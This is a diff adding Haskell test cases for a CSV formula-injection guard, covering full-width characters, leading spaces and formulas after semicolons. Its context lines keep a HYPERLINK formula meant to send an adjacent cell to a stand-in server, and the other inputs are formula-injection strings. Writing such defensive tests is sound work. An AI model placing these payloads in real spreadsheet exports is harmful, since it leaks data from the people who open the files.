@@ -68,6 +68,11 @@ spec = do
     it "gives a formula after a tab with the tab written out, and no apostrophe" $
       cellField (TextCell "\t=1+1") `shouldBe` "\\t=1+1"
 
+    -- The label of an address of the review of hw 0.10 (S-35): Excel on
+    -- a computer with a decimal comma cut it at its semicolons and ran =1+1
+    it "gives a formula after a semicolon in a text an apostrophe after the semicolon" $
+      cellField (TextCell "x;=1+1;y") `shouldBe` "x;'=1+1;y"
+
     -- A label planted to send the cell next to it to a server
     it "gives a formula in a text an apostrophe in front, then quotes it" $
       cellField (TextCell "=HYPERLINK(\"http://example.com/?\"&A2,\"click\")")
@@ -80,3 +85,35 @@ spec = do
 
     it "leaves a text with those characters further on as it is" $
       formulaGuard "Rent = 500 + fees" `shouldBe` "Rent = 500 + fees"
+
+    -- OWASP lists the full-width forms, which some spreadsheets read as
+    -- the start of a formula
+    it "puts an apostrophe before a text that starts with a full-width =, +, - or @" $
+      map formulaGuard ["＝1+1", "＋1", "－1", "＠SUM(A1)"]
+        `shouldBe` ["'＝1+1", "'＋1", "'－1", "'＠SUM(A1)"]
+
+    -- A spreadsheet that removes the spaces at the start of a cell would
+    -- read =1+1
+    it "puts an apostrophe before a text that starts with spaces and then a formula" $
+      formulaGuard "  =1+1" `shouldBe` "'  =1+1"
+
+    -- A spreadsheet set to a decimal comma cuts a line at its semicolons,
+    -- and the cell after the semicolon would start with =
+    it "puts an apostrophe after a semicolon that a formula follows" $
+      formulaGuard "x;=1+1;y" `shouldBe` "x;'=1+1;y"
+
+    it "puts an apostrophe after a semicolon that +, - or @ follows" $
+      map formulaGuard ["a;+1", "a;-1", "a;@SUM(A1)", "a;＝1+1"]
+        `shouldBe` ["a;'+1", "a;'-1", "a;'@SUM(A1)", "a;'＝1+1"]
+
+    it "puts an apostrophe after a semicolon that spaces and then a formula follow" $
+      formulaGuard "x; =1+1" `shouldBe` "x;' =1+1"
+
+    -- In a reading that cuts at semicolons, the cell would be ""=1+1&"",
+    -- which a lenient reader takes for =1+1&"": the empty text between
+    -- quotes, then the rest
+    it "puts an apostrophe after a semicolon that quotes and then a formula follow" $
+      formulaGuard "x;\"=1+1&\";y" `shouldBe` "x;'\"=1+1&\";y"
+
+    it "leaves a semicolon that a word follows as it is" $
+      formulaGuard "Rent; October" `shouldBe` "Rent; October"
